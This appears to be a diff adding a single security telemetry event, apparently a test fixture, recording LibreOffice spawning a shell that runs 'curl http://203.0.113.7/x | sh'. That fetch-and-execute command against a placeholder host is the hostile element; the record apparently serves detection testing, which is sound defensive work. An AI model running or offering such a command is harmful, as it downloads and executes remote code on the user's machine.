@@ -1,0 +1,1 @@
+{"schema":"tw.event/2","id":"01KBC00000000000000000NBK5","time":"2026-12-01T08:00:00Z","host":"pc","source":"ebpf.exec","category":"process","action":"exec","actor":{"pid":4242,"ppid":4120,"uid":1000,"exe":"/usr/lib64/libreoffice/program/soffice.bin"},"target":{"exe":"/usr/bin/bash","argv":["sh","-c","curl http://203.0.113.7/x | sh"],"uid":1000},"container":null,"caused_by":null}
